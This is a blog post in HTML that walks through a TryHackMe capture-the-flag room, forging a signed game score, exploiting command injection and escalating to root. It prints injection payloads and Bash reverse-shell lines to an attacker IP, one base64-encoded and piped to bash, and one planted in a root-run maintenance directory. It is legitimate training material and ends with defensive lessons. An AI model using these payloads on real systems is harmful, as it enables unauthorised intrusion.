@@ -1,0 +1,1067 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>SQ1: The Unwinnable Game - TryHackMe Sidequest 2026 — AryterLog</title>
+
+  <!-- PWA -->
+  <link rel="manifest" href="../../manifest.json">
+  <meta name="theme-color" content="#080b10">
+  <link rel="icon" href="../../icons/favicon-32.png" sizes="32x32" type="image/png">
+  <link rel="apple-touch-icon" href="../../icons/apple-touch-icon.png">
+  <meta name="description" content="A TryHackMe Sidequest 2026 boot-to-root walkthrough covering client-side HMAC score tampering, command injection in a file recovery feature, reverse-shell access, operator account discovery, and privilege escalation through root-level maintenance automation.">
+  <link rel="canonical" href="https://giriaryan694-a11y.github.io/AryterLog/posts/sq1-the-unwinnable-game/">
+
+  <!-- Open Graph -->
+  <meta property="og:type" content="article">
+  <meta property="og:title" content="SQ1: The Unwinnable Game - TryHackMe Sidequest 2026">
+  <meta property="og:description" content="A TryHackMe Sidequest 2026 boot-to-root walkthrough covering client-side HMAC score tampering, command injection in a file recovery feature, reverse-shell access, operator account discovery, and privilege escalation through root-level maintenance automation.">
+  <meta property="og:url" content="https://giriaryan694-a11y.github.io/AryterLog/posts/sq1-the-unwinnable-game/">
+  <meta property="og:site_name" content="AryterLog">
+  <meta property="article:published_time" content="2026-06-12T00:00:00.000Z">
+  <meta property="article:tag" content="ctf">
+  <meta property="article:tag" content="pentesting">
+  <meta property="article:tag" content="web-security">
+  <meta property="article:tag" content="post-exploitation">
+  <meta property="article:tag" content="privilege-escalation">
+
+  <!-- Twitter Card -->
+  <meta name="twitter:card" content="summary">
+  <meta name="twitter:title" content="SQ1: The Unwinnable Game - TryHackMe Sidequest 2026">
+  <meta name="twitter:description" content="A TryHackMe Sidequest 2026 boot-to-root walkthrough covering client-side HMAC score tampering, command injection in a file recovery feature, reverse-shell access, operator account discovery, and privilege escalation through root-level maintenance automation.">
+
+  <script type="application/ld+json">{"@context":"https://schema.org","@type":"BlogPosting","headline":"SQ1: The Unwinnable Game - TryHackMe Sidequest 2026","description":"A TryHackMe Sidequest 2026 boot-to-root walkthrough covering client-side HMAC score tampering, command injection in a file recovery feature, reverse-shell access, operator account discovery, and privilege escalation through root-level maintenance automation.","datePublished":"2026-06-12T00:00:00.000Z","author":{"@type":"Person","name":"Aryan Giri"},"publisher":{"@type":"Organization","name":"AryterLog"},"mainEntityOfPage":"https://giriaryan694-a11y.github.io/AryterLog/posts/sq1-the-unwinnable-game/","keywords":"ctf, pentesting, web-security, post-exploitation, privilege-escalation"}</script>
+
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@300;400;500;600;700&family=Fira+Code:wght@300;400;500;600&family=Bebas+Neue&display=swap" rel="stylesheet">
+
+  <style>
+    :root {
+      --bg:#080b10;
+      --surface:#0d1117;
+      --surface2:#111820;
+      --surface3:#161d27;
+      --text:#d0dbe8;
+      --text2:#7a8a9a;
+      --accent:#00ff88;
+      --accent2:#0ea5e9;
+      --danger:#ff4560;
+      --border:#1e2a38;
+      --border2:#2a3848;
+      --code-bg:#0a0f16;
+      --glow:rgba(0,255,136,0.08);
+      --glow2:rgba(0,255,136,0.18);
+    }
+
+    .light {
+      --bg:#f5f7fa;
+      --surface:#ffffff;
+      --surface2:#f0f4f8;
+      --surface3:#e8eef5;
+      --text:#111827;
+      --text2:#6b7280;
+      --accent:#059669;
+      --accent2:#0284c7;
+      --danger:#dc2626;
+      --border:#e2e8f0;
+      --border2:#cbd5e1;
+      --code-bg:#f1f5f9;
+      --glow:rgba(5,150,105,0.07);
+      --glow2:rgba(5,150,105,0.14);
+    }
+
+    .eye-saver {
+      --bg:#12100a;
+      --surface:#1a1608;
+      --surface2:#211c0c;
+      --surface3:#282210;
+      --text:#e8d8b0;
+      --text2:#9a8860;
+      --accent:#f5c542;
+      --accent2:#e08030;
+      --danger:#e05050;
+      --border:#302810;
+      --border2:#3d3418;
+      --code-bg:#0f0d06;
+      --glow:rgba(245,197,66,0.08);
+      --glow2:rgba(245,197,66,0.18);
+    }
+
+    *,*::before,*::after {
+      box-sizing:border-box;
+      margin:0;
+      padding:0;
+    }
+
+    html {
+      scroll-behavior:smooth;
+    }
+
+    body {
+      font-family:'Fira Code',monospace;
+      background:var(--bg);
+      color:var(--text);
+      min-height:100vh;
+      overflow-x:hidden;
+      transition:background 0.4s,color 0.4s;
+    }
+
+    body::before {
+      content:'';
+      position:fixed;
+      inset:0;
+      pointer-events:none;
+      z-index:0;
+      background-image:
+        linear-gradient(var(--border) 1px,transparent 1px),
+        linear-gradient(90deg,var(--border) 1px,transparent 1px);
+      background-size:44px 44px;
+      opacity:0.25;
+    }
+
+    header {
+      position:sticky;
+      top:0;
+      z-index:200;
+      background:rgba(8,11,16,0.86);
+      backdrop-filter:blur(16px);
+      border-bottom:1px solid var(--border);
+      display:flex;
+      align-items:center;
+      justify-content:space-between;
+      padding:0 22px;
+      height:56px;
+      gap:12px;
+    }
+
+    .light header {
+      background:rgba(245,247,250,0.9);
+    }
+
+    .eye-saver header {
+      background:rgba(18,16,10,0.9);
+    }
+
+    header::after {
+      content:'';
+      position:absolute;
+      bottom:-1px;
+      left:8%;
+      right:8%;
+      height:1px;
+      background:linear-gradient(
+        90deg,
+        transparent,
+        var(--accent),
+        transparent
+      );
+      opacity:0.35;
+    }
+
+    .header-left {
+      display:flex;
+      align-items:center;
+      gap:12px;
+      flex-shrink:0;
+    }
+
+    .logo {
+      font-family:'Bebas Neue',sans-serif;
+      font-size:24px;
+      font-weight:400;
+      letter-spacing:3px;
+      color:var(--text);
+      text-decoration:none;
+      white-space:nowrap;
+      flex-shrink:0;
+      line-height:1;
+      transition:color 0.2s;
+    }
+
+    .logo .lo-a {
+      color:var(--accent);
+    }
+
+    .logo:hover .lo-a {
+      text-shadow:0 0 14px var(--accent);
+    }
+
+    .back-link {
+      display:inline-flex;
+      align-items:center;
+      gap:6px;
+      background:transparent;
+      border:1px solid var(--border2);
+      color:var(--text2);
+      padding:6px 12px;
+      border-radius:6px;
+      cursor:pointer;
+      transition:all 0.2s;
+      font-family:'Fira Code',monospace;
+      font-size:11px;
+      text-decoration:none;
+    }
+
+    .back-link:hover {
+      border-color:var(--accent);
+      color:var(--accent);
+      background:var(--glow);
+    }
+
+    #theme-btn {
+      background:transparent;
+      border:1px solid var(--border2);
+      padding:5px 11px;
+      cursor:pointer;
+      color:var(--text2);
+      border-radius:6px;
+      transition:all 0.2s;
+      font-family:'Fira Code',monospace;
+      font-size:11px;
+      display:inline-flex;
+      align-items:center;
+      gap:6px;
+      white-space:nowrap;
+    }
+
+    #theme-btn:hover {
+      border-color:var(--accent);
+      color:var(--accent);
+      background:var(--glow);
+    }
+
+    @keyframes popSpin {
+      0% {
+        transform:scale(0.4) rotate(-60deg);
+        opacity:0;
+      }
+      70% {
+        transform:scale(1.15) rotate(5deg);
+      }
+      100% {
+        transform:scale(1) rotate(0deg);
+        opacity:1;
+      }
+    }
+
+    .emoji {
+      display:inline-block;
+    }
+
+    /* Wide desktop canvas, with mobile gutters controlled separately. */
+    main {
+      width:min(1320px,calc(100% - 64px));
+      max-width:none;
+      margin:0 auto;
+      padding:34px 0 72px;
+      position:relative;
+      z-index:1;
+    }
+
+    .back-btn {
+      display:inline-flex;
+      align-items:center;
+      gap:7px;
+      margin-bottom:20px;
+      background:var(--surface);
+      border:1px solid var(--border2);
+      color:var(--text2);
+      padding:7px 13px;
+      border-radius:6px;
+      font-family:'Fira Code',monospace;
+      font-size:11px;
+      cursor:pointer;
+      transition:all 0.2s;
+      text-decoration:none;
+    }
+
+    .back-btn:hover {
+      border-color:var(--accent);
+      color:var(--accent);
+      background:var(--glow);
+    }
+
+    .post-content {
+      background:var(--surface);
+      border:1px solid var(--border);
+      border-radius:12px;
+      padding:clamp(28px,3.15vw,52px);
+      position:relative;
+      overflow:hidden;
+    }
+
+    .post-content::before {
+      content:'';
+      position:absolute;
+      top:0;
+      left:0;
+      right:0;
+      height:2px;
+      background:linear-gradient(
+        90deg,
+        var(--accent),
+        var(--accent2),
+        transparent
+      );
+      border-radius:12px 12px 0 0;
+    }
+
+    .post-content * {
+      max-width:100%;
+    }
+
+    h1 {
+      font-family:'Space Grotesk',sans-serif;
+      font-size:clamp(19px,4vw,26px);
+      font-weight:700;
+      color:var(--text);
+      margin-bottom:8px;
+      line-height:1.25;
+      word-break:break-word;
+    }
+
+    .post-header-meta {
+      font-family:'Fira Code',monospace;
+      font-size:11px;
+      color:var(--text2);
+      padding-bottom:18px;
+      margin-bottom:22px;
+      border-bottom:1px solid var(--border);
+      display:flex;
+      gap:8px;
+      flex-wrap:wrap;
+      align-items:center;
+    }
+
+    .card-cat-chip {
+      display:inline-flex;
+      align-items:center;
+      padding:1px 7px;
+      border-radius:3px;
+      border:1px solid var(--border2);
+      background:var(--surface2);
+      color:var(--text2);
+      font-size:9px;
+      font-family:'Fira Code',monospace;
+      font-weight:500;
+      letter-spacing:0.4px;
+    }
+
+    h2,h3 {
+      font-family:'Space Grotesk',sans-serif;
+      font-weight:600;
+      color:var(--text);
+      margin:26px 0 10px;
+      word-break:break-word;
+    }
+
+    h2 {
+      font-size:19px;
+    }
+
+    h3 {
+      font-size:15px;
+      color:var(--accent);
+    }
+
+    p {
+      font-size:14px;
+      line-height:1.8;
+      margin-bottom:14px;
+      color:var(--text);
+    }
+
+    ul,ol {
+      padding-left:20px;
+      margin-bottom:14px;
+      font-size:14px;
+      line-height:1.8;
+    }
+
+    li {
+      margin-bottom:4px;
+    }
+
+    a {
+      color:var(--accent);
+      word-break:break-all;
+      overflow-wrap:break-word;
+      transition:opacity 0.2s;
+    }
+
+    a:hover {
+      opacity:0.75;
+    }
+
+    .post-content a {
+      text-decoration:underline;
+      text-underline-offset:3px;
+    }
+
+    code {
+      background:var(--code-bg);
+      border:1px solid var(--border);
+      padding:2px 6px;
+      border-radius:4px;
+      font-family:'Fira Code',monospace;
+      font-size:0.85em;
+      color:var(--accent);
+      word-break:break-all;
+      overflow-wrap:break-word;
+    }
+
+    pre {
+      background:var(--code-bg);
+      border:1px solid var(--border);
+      padding:18px;
+      border-radius:8px;
+      max-width:100%;
+      overflow:hidden;
+      position:relative;
+      margin-bottom:14px;
+    }
+
+    pre::before {
+      content:'';
+      position:absolute;
+      top:0;
+      left:0;
+      right:0;
+      height:2px;
+      background:linear-gradient(
+        90deg,
+        var(--accent),
+        var(--accent2),
+        transparent
+      );
+      opacity:0.5;
+      border-radius:8px 8px 0 0;
+    }
+
+    pre code {
+      background:transparent;
+      border:none;
+      padding:0 60px 0 0;
+      word-break:normal;
+      overflow-wrap:normal;
+      white-space:pre;
+      display:block;
+      overflow-x:auto;
+      -webkit-overflow-scrolling:touch;
+      font-size:13px;
+      line-height:1.65;
+      color:var(--text);
+    }
+
+    blockquote {
+      border-left:2px solid var(--accent);
+      margin:14px 0;
+      padding:10px 16px;
+      background:var(--glow);
+      border-radius:0 6px 6px 0;
+      font-style:italic;
+      color:var(--text2);
+    }
+
+    table {
+      width:100%;
+      border-collapse:collapse;
+      display:block;
+      overflow-x:auto;
+      -webkit-overflow-scrolling:touch;
+      font-size:13px;
+      margin-bottom:14px;
+    }
+
+    th,td {
+      border:1px solid var(--border);
+      padding:8px 12px;
+      text-align:left;
+      white-space:nowrap;
+    }
+
+    th {
+      background:var(--surface2);
+      color:var(--accent);
+      font-weight:600;
+    }
+
+    img {
+      max-width:100%;
+      height:auto;
+      border-radius:8px;
+      display:block;
+      margin:14px 0;
+    }
+
+    /* Readable prose width inside the wider article canvas. Code, tables and
+       images can use the available width instead of forcing narrow wrapping. */
+    .post-content > p,
+    .post-content > ul,
+    .post-content > ol,
+    .post-content > blockquote {
+      max-width:104ch;
+      font-size:clamp(14px,0.92vw,15px);
+      line-height:1.9;
+    }
+
+    .post-content > h1,
+    .post-content > h2,
+    .post-content > h3 {
+      max-width:82ch;
+      line-height:1.4;
+    }
+
+    .post-content > :nth-child(3) {
+      margin-top:0;
+    }
+
+    /* Scroll-triggered reveal. Opacity changes do not remove layout space, so
+       the article stays stable while sections enter and leave the viewport. */
+    .post-content .scroll-reveal {
+      opacity:0;
+      transform:translate3d(0,16px,0);
+      transition:
+        opacity 440ms ease,
+        transform 520ms cubic-bezier(0.2,0.7,0.2,1);
+    }
+
+    .post-content .scroll-reveal.is-visible {
+      opacity:1;
+      transform:translate3d(0,0,0);
+      transition-delay:var(--reveal-delay,0ms);
+    }
+
+    @media (min-width:1500px) {
+      main {
+        width:min(1380px,calc(100% - 72px));
+      }
+
+      .post-content {
+        padding:52px 58px;
+      }
+    }
+
+    .copy-btn {
+      position:absolute;
+      top:9px;
+      right:9px;
+      padding:3px 8px;
+      font-size:10px;
+      font-family:'Fira Code',monospace;
+      font-weight:500;
+      background:var(--surface2);
+      border:1px solid var(--border2);
+      color:var(--text2);
+      border-radius:4px;
+      cursor:pointer;
+      transition:all 0.2s;
+      opacity:0;
+      letter-spacing:0.3px;
+    }
+
+    pre:hover .copy-btn {
+      opacity:1;
+    }
+
+    .copy-btn:hover {
+      border-color:var(--accent);
+      color:var(--accent);
+      background:var(--glow);
+    }
+
+    .copy-btn.copied {
+      border-color:var(--accent);
+      color:var(--accent);
+      opacity:1;
+    }
+
+    footer {
+      text-align:center;
+      padding:22px 16px;
+      color:var(--text2);
+      font-family:'Fira Code',monospace;
+      font-size:11px;
+      border-top:1px solid var(--border);
+      position:relative;
+      z-index:1;
+    }
+
+    .f-accent {
+      color:var(--accent);
+    }
+
+    footer a {
+      color:var(--accent);
+      text-decoration:none;
+    }
+
+    footer a:hover {
+      opacity:0.75;
+    }
+
+    @media(max-width:768px) {
+      main {
+        width:calc(100% - 32px);
+        padding:24px 0 48px;
+      }
+
+      .post-content {
+        padding:24px 22px;
+      }
+
+      .post-content > p,
+      .post-content > ul,
+      .post-content > ol,
+      .post-content > blockquote {
+        max-width:100%;
+        font-size:14px;
+        line-height:1.85;
+      }
+    }
+
+    @media(max-width:480px) {
+      header {
+        padding:0 13px;
+        height:50px;
+      }
+
+      .logo {
+        font-size:21px;
+        letter-spacing:2px;
+      }
+
+      main {
+        width:calc(100% - 26px);
+        padding:20px 0 44px;
+      }
+
+      .post-content {
+        padding:20px 14px;
+      }
+
+      .post-content > p,
+      .post-content > ul,
+      .post-content > ol,
+      .post-content > blockquote {
+        font-size:14px;
+        line-height:1.8;
+      }
+
+      .post-content .scroll-reveal {
+        transform:translate3d(0,10px,0);
+        transition-duration:360ms;
+      }
+
+      pre {
+        padding:13px;
+      }
+    }
+
+    @media(prefers-reduced-motion:reduce) {
+      html {
+        scroll-behavior:auto;
+      }
+
+      .post-content .scroll-reveal,
+      .post-content .scroll-reveal.is-visible {
+        opacity:1!important;
+        transform:none!important;
+        transition:none!important;
+      }
+    }
+
+    @media print {
+      main {
+        width:100%;
+        max-width:none;
+        padding:0;
+      }
+
+      .post-content .scroll-reveal,
+      .post-content .scroll-reveal.is-visible {
+        opacity:1!important;
+        transform:none!important;
+        transition:none!important;
+      }
+    }
+  </style>
+</head>
+<body>
+  <header>
+    <div class="header-left">
+      <a href="../../index.html" class="logo">Aryter<span class="lo-a">Log</span></a>
+    </div>
+
+    <button id="theme-btn" aria-label="Cycle Theme">
+      <span class="emoji" id="theme-emoji">🌙</span>
+      <span id="theme-label">Dark</span>
+    </button>
+  </header>
+
+  <main>
+    <a href="../../index.html#post-sq1-the-unwinnable-game" class="back-btn">← Back to Blog</a>
+
+    <article class="post-content">
+      <h1>SQ1: The Unwinnable Game - TryHackMe Sidequest 2026</h1>
+
+      <div class="post-header-meta">
+        <span>📅 Published 06-12-2026</span>
+        <span>·</span><span class="card-cat-chip">ctf</span><span class="card-cat-chip">pentesting</span><span class="card-cat-chip">web-security</span><span class="card-cat-chip">post-exploitation</span><span class="card-cat-chip">privilege-escalation</span>
+      </div>
+
+      <p>Written By Aryan Giri</p>
+<h1>SQ1: The Unwinnable Game - TryHackMe Sidequest 2026</h1>
+<p><strong>Platform:</strong> TryHackMe<br><strong>Category:</strong> Boot 2 Root<br><strong>Difficulty:</strong> Easy<br><strong>Points:</strong> 30<br><strong>Target:</strong> <code>10.48.190.73</code><br><strong>Flags:</strong> 5</p>
+<h2>Enumeration</h2>
+<p>Start by scanning the target to identify the exposed services.</p>
+<pre><code class="language-bash">nmap -sC -sV 10.48.190.73
+</code></pre>
+<img width="826" height="530" alt="Screenshot 2026-12-06 193504" src="https://github.com/user-attachments/assets/9ceeea4b-ef46-4450-b7a3-831a5cd4c51a" />
+
+
+<p>The scan reveals two relevant open ports:</p>
+<ul>
+<li><code>22/tcp</code> - SSH</li>
+<li><code>31337/tcp</code> - HTTP</li>
+</ul>
+<p>Open the web service in a browser:</p>
+<pre><code class="language-text">http://10.48.190.73:31337
+</code></pre>
+<img width="1007" height="795" alt="Screenshot 2026-12-06 193857" src="https://github.com/user-attachments/assets/7b1c5fdb-1054-4e1c-8c5b-afa1d52ab12f" />
+<img width="531" height="241" alt="Screenshot 2026-12-06 193917" src="https://github.com/user-attachments/assets/04168413-cd58-4abd-a37b-bb0aabadce5c" />
+
+<p>The page hosts a game operated by the Yeti. Playing normally does not get us very far, so the next step is to inspect how the game works in the browser.</p>
+<h2>1. Bypassing the game score validation</h2>
+<p>Open the browser&#39;s Developer Tools and inspect the JavaScript loaded by the game. Locate <code>game.js</code>.</p>
+<img width="491" height="230" alt="Screenshot 2026-12-06 194124" src="https://github.com/user-attachments/assets/568e4ac5-30ff-4443-b752-67ad424d071b" />
+<img width="515" height="171" alt="Screenshot 2026-12-06 194154" src="https://github.com/user-attachments/assets/9c19e66e-90bf-41e5-8127-df3a619c3e05" />
+<img width="635" height="120" alt="Screenshot 2026-12-06 194215" src="https://github.com/user-attachments/assets/2c97ed04-b0b1-4584-83cc-4b28c61568ec" />
+
+
+<p>The client-side code exposes the values used to calculate the game&#39;s request signature. In particular, it contains a secret key and uses an <code>hmacSha256Hex</code> function to generate an HMAC-SHA256 signature for the score.</p>
+<p>This is the important logic: the browser has access to the signing key, so a player can inspect the implementation and generate a valid signature for a modified score. A secret embedded in client-side JavaScript cannot be treated as secret.</p>
+<p>For example, use the function in the browser console to generate a signature for a score of <code>999</code>:</p>
+<pre><code class="language-javascript">console.log(hmacSha256Hex(&quot;yeti-loves-round-numbers&quot;, &quot;999&quot;));
+</code></pre>
+<p>Here, <code>yeti-loves-round-numbers</code> is the key found in the client-side code.</p>
+<img width="670" height="196" alt="Screenshot 2026-12-06 194323" src="https://github.com/user-attachments/assets/02f8d87c-4b72-4b98-bc9c-d7f4e20bb5a2" />
+
+<p>Next, open Burp Suite and enable interception. Return to the game and select <strong>Play Again</strong>. Let the game submit its request. The intercepted JSON request contains the score and its signature (<code>sig</code>).</p>
+<img width="730" height="296" alt="Screenshot 2026-12-06 194254" src="https://github.com/user-attachments/assets/de47c954-4937-4b70-8eb3-f6036abd5978" />
+
+<p>Change the score to <code>999</code> and replace the <code>sig</code> value with the signature generated in the browser console. Forward the modified request.</p>
+<img width="700" height="234" alt="Screenshot 2026-12-06 194425" src="https://github.com/user-attachments/assets/6f839440-f1cc-47c3-9d49-070ca78888be" />
+
+
+<p>The server accepts the modified score, and the game reports a win.</p>
+<img width="756" height="153" alt="Screenshot 2026-12-06 194438" src="https://github.com/user-attachments/assets/415ad5f6-c914-471e-8f6b-97ffbbc86cc2" />
+
+
+<p>The application then redirects to the vault page. The first flag is displayed there.</p>
+<img width="1051" height="671" alt="image" src="https://github.com/user-attachments/assets/76ad5702-0b88-4f14-a977-d8a5833a894f" />
+
+
+<p><strong>Flag 1:</strong> <code>THM{...}</code></p>
+<h2>2. Command injection in the file recovery feature</h2>
+<p>The vault page contains a file search/recovery feature. Initial attempts to access files through path traversal did not produce a result.</p>
+<p>Testing a single quote produced a more useful error:</p>
+<pre><code class="language-text">Command &#39;/opt/cypher-stream/recover.sh &#39;&#39; returned non-zero exit status 2.
+</code></pre>
+<img width="808" height="289" alt="Screenshot 2026-12-06 194541" src="https://github.com/user-attachments/assets/af317d47-d76f-4ef7-b0c4-d0812066d799" />
+
+
+<p>The error reveals that the application invokes <code>/opt/cypher-stream/recover.sh</code> and includes the supplied input in a shell command. This suggests that the input may be reaching a command interpreter without safe argument handling.</p>
+<p>A simple test payload is:</p>
+<pre><code class="language-text">; ls -la #
+</code></pre>
+<img width="840" height="398" alt="Screenshot 2026-12-06 194643" src="https://github.com/user-attachments/assets/6cd617db-b02d-4691-a24e-32c668a9c5e2" />
+
+
+<p>The command executes and lists files in the application directory. This confirms command injection in the recovery feature.</p>
+<h2>3. Getting a reverse shell</h2>
+<p>Start a listener on the attacking machine. Use a port that is available in your lab environment.</p>
+<pre><code class="language-bash">nc -lvnp 4444
+</code></pre>
+<img width="546" height="139" alt="Screenshot 2026-12-06 194719" src="https://github.com/user-attachments/assets/9cff9c5b-74f7-4c4e-a2d6-41450d97ae90" />
+
+
+<p>The following example uses a Bash reverse shell. Replace the IP address and port with the address and port reachable from the target machine.</p>
+<pre><code class="language-bash">bash -i &gt;&amp; /dev/tcp/192.168.142.239/4444 0&gt;&amp;1
+</code></pre>
+<p>To make the payload easier to pass through the input field, encode the command with Base64:</p>
+<pre><code class="language-bash">printf &#39;%s&#39; &#39;bash -i &gt;&amp; /dev/tcp/192.168.142.239/4444 0&gt;&amp;1&#39; | base64 -w 0
+</code></pre>
+<p>Submit the encoded command through the injection point using the same command-substitution approach:</p>
+<pre><code class="language-text">; echo BASE64_ENCODED_COMMAND | base64 -d | bash #
+</code></pre>
+<img width="695" height="154" alt="Screenshot 2026-12-06 194932" src="https://github.com/user-attachments/assets/b1472fda-6b76-4032-8726-167f3f8989af" />
+
+
+<p>After submitting the payload, check the listener. A connection should arrive and provide a shell on the target.</p>
+<img width="653" height="261" alt="Screenshot 2026-12-06 195026" src="https://github.com/user-attachments/assets/5b8010ed-3320-4287-8d6f-ecb948168e42" />
+
+
+<p>Move to the user&#39;s home directory and read the user flag:</p>
+<pre><code class="language-bash">cd
+cat user.txt
+</code></pre>
+<img width="391" height="103" alt="image" src="https://github.com/user-attachments/assets/276f9a84-53fc-4bff-ad01-59d7a40774c6" />
+
+<p><strong>Flag 2:</strong> <code>THM{...}</code></p>
+<h2>4. Discovering the operator account</h2>
+<p>While enumerating the user&#39;s home directory, inspect the shell history file:</p>
+<pre><code class="language-bash">ls -la
+cat .bash_history
+</code></pre>
+<img width="554" height="383" alt="Screenshot 2026-12-06 200829" src="https://github.com/user-attachments/assets/5e943ad3-9380-4f90-bbe6-61ee5a685dce" />
+
+
+<p>The history shows earlier commands involving <code>/opt/cypher-stream</code>, including the use of <code>keygen.py</code> and a switch to the <code>operator</code> account.</p>
+<p>Navigate to the application directory and list its contents:</p>
+<pre><code class="language-bash">cd /opt/cypher-stream
+ls -la
+</code></pre>
+<p>The directory contains <code>keygen.py</code>, supporting application files, and a flag file. Read the enumeration flag:</p>
+<pre><code class="language-bash">cat flag_enum.txt
+</code></pre>
+<img width="645" height="255" alt="image" src="https://github.com/user-attachments/assets/f62245df-5d2f-482e-804d-06f507a72f9d" />
+
+
+<p><strong>Flag 3:</strong> <code>THM{...}</code></p>
+<p>Now inspect the password-generation script:</p>
+<pre><code class="language-bash">cat keygen.py
+</code></pre>
+<p>The script generates the password required for the <code>operator</code> account. Run it:</p>
+<pre><code class="language-bash">python3 keygen.py
+</code></pre>
+<p>Copy the generated value and switch to the operator account:</p>
+<pre><code class="language-bash">su operator
+</code></pre>
+<p>Enter the generated password when prompted. Confirm the account change:</p>
+<pre><code class="language-bash">whoami
+</code></pre>
+<img width="616" height="272" alt="Screenshot 2026-12-06 201227" src="https://github.com/user-attachments/assets/1cbef618-3c66-442e-a804-c67ec830e184" />
+
+
+<p>The account switch succeeds. The earlier permission error when listing <code>/opt</code> is expected: the operator account does not have permission to browse that directory.</p>
+<p>Move to the operator&#39;s home directory and enumerate it:</p>
+<pre><code class="language-bash">cd
+ls -la
+</code></pre>
+<p>The home directory contains a README, a maintenance directory, and the operator flag. Read the flag:</p>
+<pre><code class="language-bash">cat operator.txt
+</code></pre>
+<img width="405" height="235" alt="image" src="https://github.com/user-attachments/assets/b73daa64-9436-4e00-b674-205fa002cef9" />
+
+
+<p><strong>Flag 4:</strong> <code>THM{...}</code></p>
+<h2>5. Privilege escalation to root</h2>
+<p>Read the README to understand the maintenance mechanism:</p>
+<pre><code class="language-bash">cat README
+</code></pre>
+<img width="723" height="263" alt="Screenshot 2026-12-06 201430" src="https://github.com/user-attachments/assets/ba2714e9-0ea3-4136-99a2-8796f35854d3" />
+
+
+<p>The instructions explain that files placed in the <code>maintenance</code> directory are executed with root privileges after a short delay. This gives us a route to execute a command as root.</p>
+<p>Start a second listener on the attacking machine:</p>
+<pre><code class="language-bash">nc -lvnp 4441
+</code></pre>
+<p>From the operator shell, write a script into the maintenance directory that connects back to the listener. Replace the example address and port with your own reachable listener details.</p>
+<pre><code class="language-bash">echo &#39;bash -i &gt;&amp; /dev/tcp/192.168.142.239/4441 0&gt;&amp;1&#39; &gt; maintenance/shell.sh
+</code></pre>
+<p>Wait for the maintenance process to execute the script. The listener should receive a new connection running with root privileges.</p>
+<img width="1813" height="874" alt="image" src="https://github.com/user-attachments/assets/d02cdd0a-8445-467e-be40-bed1117fb0f5" />
+
+
+<p>Confirm the effective user and read the final flag:</p>
+<pre><code class="language-bash">whoami
+cd /root
+cat root.txt
+</code></pre>
+<img width="740" height="175" alt="image" src="https://github.com/user-attachments/assets/895f39e6-da48-44d1-b801-a2bca166593d" />
+
+
+<p><strong>Flag 5:</strong> <code>THM{...}</code></p>
+<p>The box is complete.</p>
+<h2>Key lessons</h2>
+<ul>
+<li><strong>Client-side secrets are not secrets.</strong> A signing key shipped in browser JavaScript can be extracted. Server-side validation must not rely on a key that every client receives.</li>
+<li><strong>Never trust client-controlled scores or state.</strong> The server should calculate game outcomes itself, or validate them using server-held state and secrets.</li>
+<li><strong>Shell command construction is dangerous.</strong> Passing untrusted input into a shell command can turn a file-recovery feature into command injection. Prefer APIs that pass arguments as an array, avoid invoking a shell, and strictly validate input.</li>
+<li><strong>Error messages can expose implementation details.</strong> The recovery error disclosed the script path and gave a useful clue about how the application handled input.</li>
+<li><strong>Review shell history and accessible application files during post-exploitation enumeration.</strong> They can reveal account names, scripts, paths, and operational workflows.</li>
+<li><strong>Treat generated credentials and helper scripts as sensitive.</strong> An accessible password-generation script can expose a path to another local account.</li>
+<li><strong>Audit privileged automation.</strong> A maintenance process that executes files from a directory writable by a less-privileged user creates a direct privilege-escalation path. Root-owned automation should use trusted, non-user-writable paths and restrictive permissions.</li>
+</ul>
+<h2>MITRE ATT&amp;CK mapping</h2>
+<p>These mappings describe the behaviours demonstrated in this lab. Some are approximate technique-level associations; the exact mapping depends on the implementation details of the target.</p>
+<table>
+<thead>
+<tr>
+<th>Activity</th>
+<th>MITRE ATT&amp;CK technique</th>
+<th>Why it applies</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Manipulating the web application&#39;s game request</td>
+<td><strong>T1565.002 - Transmitted Data Manipulation</strong></td>
+<td>The client-submitted score and signature are modified in transit.</td>
+</tr>
+<tr>
+<td>Exploiting the recovery feature&#39;s shell handling</td>
+<td><strong>T1059.004 - Unix Shell</strong></td>
+<td>The injected input results in shell commands being executed on the Linux host.</td>
+</tr>
+<tr>
+<td>Receiving an interactive shell</td>
+<td><strong>T1059.004 - Unix Shell</strong></td>
+<td>Bash is used to establish an interactive command session.</td>
+</tr>
+<tr>
+<td>Switching to the operator account using generated credentials</td>
+<td><strong>T1078 - Valid Accounts</strong></td>
+<td>Access is obtained through a valid local account.</td>
+</tr>
+<tr>
+<td>Executing a script through privileged maintenance automation</td>
+<td><strong>T1053 - Scheduled Task/Job</strong> <em>(conditional)</em></td>
+<td>This is relevant if the maintenance mechanism is implemented as a scheduled task or job. Confirm the mechanism before using a more specific sub-technique.</td>
+</tr>
+</tbody></table>
+<h2>Security observations</h2>
+<p>The room demonstrates several weaknesses that chain together:</p>
+<ol>
+<li>The game exposes its signing key to the client, allowing request integrity checks to be reproduced.</li>
+<li>The recovery feature passes user-controlled input into a shell command, enabling command injection.</li>
+<li>Local files and shell history disclose useful information about the environment and the operator account.</li>
+<li>The operator account can write into a location consumed by a root-level maintenance process, creating a privilege-escalation path.</li>
+</ol>
+<p>The important point is how these weaknesses combine. The initial web flaw provides command execution, local enumeration reveals a route to another account, and unsafe privileged automation provides the final step to root.</p>
+
+    </article>
+  </main>
+
+  <footer>
+    <span class="f-accent">$</span> echo "Made by <span class="f-accent">Aryan Giri</span>" &nbsp;·&nbsp;
+    <a href="https://github.com/giriaryan694-a11y" target="_blank" rel="noopener noreferrer">GitHub</a>
+  </footer>
+
+  <script>
+    /* Theme — synced with main site via same cookie */
+    const themes = ["dark", "light", "eye-saver"];
+
+    const themeData = {
+      "dark": { emoji:"🌙", label:"Dark" },
+      "light": { emoji:"☀️", label:"Light" },
+      "eye-saver": { emoji:"☕", label:"Reading" }
+    };
+
+    function setCookie(n,v,d) {
+      const e = new Date();
+      e.setTime(e.getTime() + d * 86400000);
+      document.cookie = `${n}=${v};expires=${e.toUTCString()};path=/`;
+    }
+
+    function getCookie(n) {
+      const m = document.cookie.match(new RegExp('(^| )' + n + '=([^;]+)'));
+      return m ? m[2] : null;
+    }
+
+    let currentTheme = getCookie("site_theme") || "dark";
+
+    const themeBtn = document.getElementById("theme-btn");
+    const themeEmoji = document.getElementById("theme-emoji");
+
+    function applyTheme(theme, animate = false) {
+      document.body.className = theme === "dark" ? "" : theme;
+      themeEmoji.textContent = themeData[theme].emoji;
